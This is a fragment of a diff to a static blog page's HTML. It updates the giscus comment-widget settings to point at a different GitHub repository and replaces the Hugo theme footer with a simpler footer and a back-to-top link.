+        <div class="giscus"></div>
+        <script
+          src="https://giscus.app/client.js"
+          data-repo="17wss/17wss.github.io"
+          data-repo-id="R_kgDOMVSClg"
+          data-category="General"
+          data-category-id="DIC_kwDOMVSCls4CkejD"
+          data-mapping="pathname"
+          data-strict="1"
+          data-reactions-enabled="0"
+          data-emit-metadata="0"
+          data-input-position="top"
+          data-theme="light"
+          data-lang="en"
+          data-loading="lazy"
+          crossorigin="anonymous"
+          async
+        ></script>
+      </section>
+    </article>
+  </main>
+  <footer class="footer">
+    <span>&copy; 2026 Tech101</span> &middot;
+    <a href="https://github.com/17wss" target="_blank" rel="noopener noreferrer">GitHub</a> &middot;
+    <a href="../../post/">Posts</a> &middot;
+    <a href="../../tags/">Tags</a> &middot;
+    <a href="../../index.xml">RSS</a>
   </footer>
-  
-
-  
-  
-
-  
-  
-
-  
-  
-
-  
-
-
-  
-  <div class="giscus mt-24"></div>
-  <script
-    src="https://giscus.app/client.js"
-    data-repo="leo950413/leo950413.github.io"
-    data-repo-id="R_kgDOMVSClg"
-    data-category="General"
-    data-category-id="DIC_kwDOMVSCls4CkejD"
-    data-mapping="url"
-    data-strict="1"
-    data-reactions-enabled="0"
-    data-emit-metadata="0"
-    data-input-position="top"
-    data-theme="noborder_dark"
-    data-lang="zh-CN"
-    data-loading="lazy"
-    crossorigin="anonymous"
-    async
-  ></script>
-  
-</article>
-
-
-    </main>
-
-    <footer
-  class="opaco mx-auto flex h-[4.5rem] max-w-3xl items-center px-8 text-[0.9em] opacity-60"
->
-  <div class="mr-auto">
-    &copy; 2025
-    <a class="link" href="https://leo950413.github.io/">Tech101</a>
-  </div>
-  <a class="link mx-6" href="https://gohugo.io/" rel="noopener" target="_blank"
-    >Powered by Hugo️️</a
-  >️
-  <a
-    class="link"
-    href="https://github.com/nanxiaobei/hugo-paper"
-    rel="noopener"
-    target="_blank"
-    >✎ Paper</a
-  >
-</footer>
-
-  </body>
+  <a href="#top" aria-label="Back to top" class="top-link" id="top-link">
+    <svg viewBox="0 0 12 6" aria-hidden="true"><path d="M12 6H0l6-6z" /></svg>
+  </a>
+</body>
 </html>
